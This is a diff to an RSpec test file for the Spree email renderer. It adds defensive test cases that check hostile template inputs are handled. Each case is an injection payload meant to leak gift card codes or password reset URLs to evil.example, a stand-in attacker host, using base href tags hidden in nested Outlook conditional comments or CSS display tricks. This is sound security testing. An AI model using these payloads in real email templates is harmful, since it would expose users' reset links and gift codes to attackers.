@@ -244,6 +244,15 @@ describe Spree::Emails::Renderer do
         '<!--[if mso]><!--><a href="{{ gift_card.code }}">Use</a><!--<![endif]--></mj-raw>',
       'text whose line break other clients alone show' =>
         'https://evil.example/r?u=<!--[if !mso]><!--><div><!--<![endif]-->{{ reset_url }}<!--[if !mso]><!--></div><!--<![endif]-->',
+      'a link on a page with a base address in nested Outlook conditions' =>
+        '<mj-raw><!--[if mso]><!--[if mso]><base href="https://evil.example/"><![endif]--><![endif]-->' \
+        '<a href="{{ gift_card.code }}">Use</a></mj-raw>',
+      'a link on a page with a base address after an unclosed Outlook condition' =>
+        '<mj-raw><!--[if mso]><!--[if mso]><base href="https://evil.example/"><![endif]--><a href="{{ gift_card.code }}">Use</a></mj-raw>',
+      'text joined to another address by a block shown as a table cell' =>
+        'https://evil.example/r?u=<div style="display: table-cell">{{ reset_url }}</div>',
+      'text joined to another address by a block shown as a table row' =>
+        'https://evil.example/r?u=<div style="display: table-row">{{ reset_url }}</div>',
       'a title in the body' => 'https://evil.example/r?u=<title>{{ reset_url }}</title>',
       'a page whose stylesheet runs blocks inline' =>
         '<mj-raw><style>div { display: inline }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
